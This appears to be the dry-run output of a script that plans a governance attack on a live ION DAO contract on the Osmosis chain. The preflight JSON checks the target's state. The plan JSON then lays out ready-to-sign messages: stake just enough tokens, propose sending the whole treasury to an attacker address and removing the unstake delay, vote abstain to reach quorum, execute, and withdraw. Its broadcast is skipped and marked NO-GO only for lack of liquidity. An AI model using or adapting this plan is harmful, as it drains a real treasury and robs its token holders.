@@ -1,0 +1,199 @@
+=== EX-83 ION DAO preflight ===
+{
+ "chain_id": "osmosis-1",
+ "lcd_network": "osmosis-1",
+ "height": 78714437,
+ "block_time": "2026-12-22T01:44:33.462947440Z",
+ "block_hash": null,
+ "dao": "osmo1k8re7jwz6rnnwrktnejdwkwnncte7ek7gt29gvnl3sdrg9mtnqkse6nmqm",
+ "stake": "osmo1yg8930mj8pk288lmkjex0qz85mj8wgtns5uzwyn2hs25pwdnw42sf745wc",
+ "code_id_dao": 1900,
+ "code_id_stake": 2,
+ "code_hash_dao_live": "37bb98453ddf9495c2cdf9a2667d515164ef9e09b15385921eaba9270d148f3e",
+ "code_hash_dao_expected": "37bb98453ddf9495c2cdf9a2667d515164ef9e09b15385921eaba9270d148f3e",
+ "code_hash_dao_match": true,
+ "code_dao_bytes": 447489,
+ "code_hash_stake_live": "9306b0ce4aa88ab4e0750bbc42226231c423b8d36ca14da752343a873dbc749a",
+ "code_hash_stake_expected": "9306b0ce4aa88ab4e0750bbc42226231c423b8d36ca14da752343a873dbc749a",
+ "code_hash_stake_match": true,
+ "code_stake_bytes": 248090,
+ "dao_admin": "",
+ "stake_admin": "osmo1k8re7jwz6rnnwrktnejdwkwnncte7ek7gt29gvnl3sdrg9mtnqkse6nmqm",
+ "dao_paused_raw": null,
+ "gov_token": "uion",
+ "threshold": {
+  "threshold": "0.5",
+  "quorum": "0.3",
+  "veto_threshold": "0.3"
+ },
+ "voting_period": {
+  "time": 604800
+ },
+ "proposal_deposit_uion": "500000",
+ "legacy_deposit_claim_cutoff_height": 66198261,
+ "proposal_count": 39,
+ "last_proposal_status": "rejected",
+ "dao_uion_balance": "1931931671",
+ "dao_token_balances": [
+  {
+   "denom": "uion",
+   "amount": "1931931671"
+  }
+ ],
+ "stake_total_value_uion": "1722266657",
+ "stake_total_power_uion": "1722266657",
+ "stake_unstaking_duration": {
+  "time": 1209600
+ },
+ "min_stake_uion": "738114282",
+ "min_stake_ion": 738.114282,
+ "deposit_uion": "500000",
+ "required_total_uion": "738614282",
+ "required_total_ion": 738.614282,
+ "stake_uion_planned": "738114282",
+ "dex_uion_reserves_raw": "734386434",
+ "dex_uion_reserves_ion": 734.386434,
+ "dex_uion_pools": 66,
+ "gamm_pools": 2096,
+ "cl_pools": 1315,
+ "liquidity_sufficient_for_min_stake": false,
+ "liquidity_sufficient_for_stake_plus_deposit": false,
+ "sender": null,
+ "sender_uion": null,
+ "sender_osmo": null,
+ "sender_ok": false,
+ "fee_uosmo": "30000",
+ "gas_limit": "600000",
+ "no_go": true
+}
+NO_GO_WARNING: live DEX uion reserves 734.386434 ION < minimum stake 738.114282 ION; acquisition via Osmosis DEX is impossible. Broadcast requires CONFIRM_NO_GO_OVERRIDE=YES (only after verified OTC acquisition).
+=== EX-83 ION DAO plan (read-only) ===
+{
+ "chain_id": "osmosis-1",
+ "height": 78714437,
+ "block_time": "2026-12-22T01:44:33.462947440Z",
+ "dao": "osmo1k8re7jwz6rnnwrktnejdwkwnncte7ek7gt29gvnl3sdrg9mtnqkse6nmqm",
+ "stake": "osmo1yg8930mj8pk288lmkjex0qz85mj8wgtns5uzwyn2hs25pwdnw42sf745wc",
+ "proposal_id_expected": 40,
+ "attacker": "<OSMOSIS_ADDRESS or OSMOSIS_MNEMONIC required to fill address>",
+ "stake_uion": "738114282",
+ "deposit_uion": "500000",
+ "total_required_uion_ion": 738.614282,
+ "treasury_uion_to_drain": "1931931671",
+ "treasury_ion": 1931.931671,
+ "treasury_nominal_usd_defillama": 6892.75141100532,
+ "live_liquidity_capped_exit_usd": 668.97,
+ "dex_uion_reserves_ion": 734.386434,
+ "min_stake_ion": 738.114282,
+ "acquisition_possible_on_dex": false,
+ "vote_option": "abstain",
+ "voting_period_s": 604800,
+ "earliest_execute_utc": "2026-12-29T01:44:33.462Z",
+ "lock_note": "Proposal includes stake update_config(admin=null,duration=null); after execute, Unstake returns principal immediately. Best lock = 7-day voting period; without update message it is 14 days.",
+ "messages": {
+  "stake": {
+   "contract": "osmo1yg8930mj8pk288lmkjex0qz85mj8wgtns5uzwyn2hs25pwdnw42sf745wc",
+   "msg": {
+    "stake": {}
+   },
+   "funds": [
+    {
+     "denom": "uion",
+     "amount": "738114282"
+    }
+   ]
+  },
+  "propose": {
+   "contract": "osmo1k8re7jwz6rnnwrktnejdwkwnncte7ek7gt29gvnl3sdrg9mtnqkse6nmqm",
+   "msg": {
+    "propose": {
+     "title": "ION DAO treasury transfer",
+     "link": "",
+     "description": "EX-83 all-abstain quorum test / treasury transfer + remove unstake delay",
+     "msgs": [
+      {
+       "bank": {
+        "send": {
+         "to_address": "<ATTACKER_OSMO_ADDRESS>",
+         "amount": [
+          {
+           "denom": "uion",
+           "amount": "1931931671"
+          }
+         ]
+        }
+       }
+      },
+      {
+       "wasm": {
+        "execute": {
+         "contract_addr": "osmo1yg8930mj8pk288lmkjex0qz85mj8wgtns5uzwyn2hs25pwdnw42sf745wc",
+         "msg": "eyJ1cGRhdGVfY29uZmlnIjp7ImFkbWluIjpudWxsLCJkdXJhdGlvbiI6bnVsbH19",
+         "funds": []
+        }
+       }
+      }
+     ]
+    }
+   },
+   "funds": [
+    {
+     "denom": "uion",
+     "amount": "500000"
+    }
+   ]
+  },
+  "vote": {
+   "contract": "osmo1k8re7jwz6rnnwrktnejdwkwnncte7ek7gt29gvnl3sdrg9mtnqkse6nmqm",
+   "msg": {
+    "vote": {
+     "proposal_id": 40,
+     "vote": "abstain"
+    }
+   },
+   "funds": []
+  },
+  "execute": {
+   "contract": "osmo1k8re7jwz6rnnwrktnejdwkwnncte7ek7gt29gvnl3sdrg9mtnqkse6nmqm",
+   "msg": {
+    "execute": {
+     "proposal_id": 40
+    }
+   },
+   "funds": []
+  },
+  "claim_deposit": {
+   "contract": "osmo1k8re7jwz6rnnwrktnejdwkwnncte7ek7gt29gvnl3sdrg9mtnqkse6nmqm",
+   "msg": {
+    "claim_deposit": {
+     "proposal_id": 40
+    }
+   },
+   "funds": []
+  },
+  "unstake": {
+   "contract": "osmo1yg8930mj8pk288lmkjex0qz85mj8wgtns5uzwyn2hs25pwdnw42sf745wc",
+   "msg": {
+    "unstake": {
+     "amount": "738114282"
+    }
+   },
+   "funds": []
+  },
+  "claim": {
+   "contract": "osmo1yg8930mj8pk288lmkjex0qz85mj8wgtns5uzwyn2hs25pwdnw42sf745wc",
+   "msg": {
+    "claim": {}
+   },
+   "funds": []
+  }
+ },
+ "unsigned_fee": {
+  "denom": "uosmo",
+  "amount": "30000",
+  "gas": "600000"
+ },
+ "broadcast_requires": "--broadcast <step> + CONFIRM_BROADCAST=YES + CONFIRM_NO_GO_OVERRIDE=YES + OSMOSIS_MNEMONIC",
+ "no_go_warning": "EX-83 NO-GO: required 738.614282 ION > total Osmosis uion pool reserves 734.386434 ION; exit liquidity ~$669 vs nominal >$2,635."
+}
+SIMULATE_SKIPPED: OSMOSIS_MNEMONIC not set (read-only dry-run plan only; no broadcast)
